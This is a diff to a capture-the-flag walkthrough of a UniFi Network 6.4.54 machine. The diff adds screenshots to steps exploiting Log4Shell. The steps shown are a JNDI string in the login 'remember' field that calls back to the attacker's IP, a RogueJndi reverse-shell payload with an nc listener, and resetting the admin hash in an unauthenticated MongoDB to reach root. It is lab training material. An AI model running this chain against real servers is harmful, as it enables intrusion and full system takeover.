@@ -43,6 +43,8 @@ nmap -sT -Pn -sCV <TARGET_IP>
 | 8443 | HTTPS — nmap labels it `nagios-nsca`, but the `http-title` and the certificate say **UniFi Network** |
 | 8843, 8880 | HTTP (Apache Tomcat) |
 
+![Nmap scan results](images/01-nmap.png)
+
 Lesson here: the service name guessed by nmap can be wrong. The page title and the TLS certificate told the real story.
 
 ### Web on 8443
@@ -51,17 +53,25 @@ The login page of UniFi Network shows the version: **6.4.54**. Searching that ve
 ## 2. Foothold / Exploitation
 
 ### Confirming the vulnerability
-I captured the login request (`POST /api/login`) in Burp and sent it to Repeater. The `remember` field is logged by the server, so I put the JNDI string there:
+I captured the login request (`POST /api/login`) in Burp and sent it to Repeater.
+
+![Login request captured in Burp](images/02-burp-login-request.png)
+
+The `remember` field is logged by the server, so I put the JNDI string there:
 
 ```json
 "remember": "${jndi:ldap://<TUN0_IP>/test}"
 ```
+
+![JNDI test string in the remember field](images/03-burp-jndi-test.png)
 
 On my machine I listened for LDAP traffic (port 389):
 
 ```bash
 sudo tcpdump -i tun0 port 389
 ```
+
+![tcpdump shows the target connecting to port 389](images/04-tcpdump-ldap-callback.png)
 
 The target connected back to me. That proves the server processes the JNDI lookup, so it is vulnerable.
 
@@ -74,6 +84,8 @@ java -jar target/RogueJndi-1.1.jar --command "bash -c {echo,<BASE64>}|{base64,-d
 nc -lvnp 4444
 ```
 
+![Payload encoded and rogue-jndi running](images/05-rogue-jndi.png)
+
 Then in Burp the `remember` field points to the `o=tomcat` path of the rogue server:
 
 ```json
@@ -81,6 +93,8 @@ Then in Burp the `remember` field points to the `o=tomcat` path of the rogue ser
 ```
 
 The listener received a shell as `unifi`.
+
+![Reverse shell received](images/06-nc-shell.png)
 
 ### Upgrading the shell
 The raw shell has no prompt and `Ctrl+C` kills it. This gives a proper pseudo-terminal:
@@ -104,11 +118,15 @@ ps aux | grep mongo
 # ... --bind_ip 127.0.0.1 --port 27117 ...
 ```
 
+![Shell upgrade, user flag (redacted) and MongoDB process](images/07-shell-upgrade-mongo-process.png)
+
 UniFi stores its data in the `ace` database. MongoDB had no authentication, so as `unifi` I could read the `admin` collection:
 
 ```bash
 mongo --port 27117 ace --eval "db.admin.find().forEach(printjson);"
 ```
+
+![Administrator document in MongoDB (hash redacted)](images/08-mongo-admin-find.png)
 
 The `administrator` user has its password hash in the `x_shadow` field (`<REDACTED>`).
 
@@ -123,12 +141,18 @@ mkpasswd -m sha-512 <MY_PASSWORD>
 mongo --port 27117 ace --eval 'db.admin.update({"_id": ObjectId("<ADMIN_ID>")}, {$set:{"x_shadow":"<NEW_HASH>"}})'
 ```
 
+![Admin hash replaced (hash redacted)](images/09-mongo-update-hash.png)
+
 ### From the web panel to root
 I logged in to the UniFi panel as `administrator` with my new password. In **Settings > Site > Device Authentication** the panel shows the SSH username and password used for devices, and it was `root` with its password (`<REDACTED>`).
+
+![Logged in to UniFi as administrator](images/10-unifi-dashboard.png)
 
 ```bash
 ssh root@<TARGET_IP>
 ```
+
+![SSH as root](images/11-root-ssh.png)
 
 ```
 /root/root.txt  ->  <REDACTED>
